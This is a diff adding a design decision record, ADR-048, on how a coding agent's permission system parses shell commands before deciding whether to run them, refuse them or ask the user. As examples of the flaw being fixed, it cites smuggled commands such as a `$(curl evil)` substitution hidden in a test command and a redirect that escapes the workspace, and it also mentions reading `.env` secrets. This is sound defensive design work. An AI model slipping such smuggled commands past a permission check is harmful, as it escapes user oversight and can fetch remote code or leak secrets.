@@ -1120,3 +1120,26 @@ Short ADR-style records of significant choices made during the production overha
 - **Consequences:** the names are a judgement call, and a fixture called `test.key` will ask. The reverse also holds: a
   secret in `config.py` is not recognised, which is why this sits beside the prompt rule on file contents and does
   not replace it.
+
+## ADR-048 — Commands are read, not pattern-matched, and only network commands ask about it
+
+- **Status:** Implemented (2026-11-01), Phase 1 of the coding agent plan. The network decision is the owner's, in the
+  approved plan, following the design document. It replaces the earlier rule that every command on a trusted host asks.
+- **Context:** the allowlist split only on chain operators, so `npm test $(curl evil)` and `pytest > ../../x` passed as
+  `npm test` and `pytest`. And every command on the local sandbox asked a network question: two prompts per command,
+  even in Full auto.
+- **Decision:** `tools/code/shell_parse.py` reads a command the way a shell does: quotes, chains, `$()`, backticks,
+  parentheses, redirects. A command is allowlisted only when every simple command in it is, nested ones included, none
+  of its paths or redirects leave the workspace, and no variable decides part of it. What cannot be read is on no list.
+  The regular expressions stay as a second line, on the raw text.
+- **Decision:** refused in every mode: a redirect into `.git` or out of the workspace. Asked in every mode, Full auto
+  included: any command naming a file that may hold secrets or version control's own files, and any command that cannot
+  be read to the end. These follow ADR-047's rules, so `cat .env` cannot do what `read_file` must ask about.
+- **Decision:** Auto runs `DEFAULT_SAFE_COMMANDS` without asking: test runners, formatters, linters, read-only git and
+  read-only shell tools. Anything else asks. Project checks follow the same list.
+- **Decision:** only a command that may need the network asks about it. On a trusted host that question was never a
+  limit: any program can open a socket, whatever was answered. Docker still enforces `--network none`.
+- **Consequences:** on a trusted host a command can reach the network with no question, which the app must say plainly:
+  the sandbox tier badge in Phase 4 is part of this decision. Running a project's tests runs its code, so the safe list
+  is a statement about intent, and not isolation. A parser can be wrong about a shell, so it errs toward asking, and
+  Docker remains the boundary for code you do not trust.
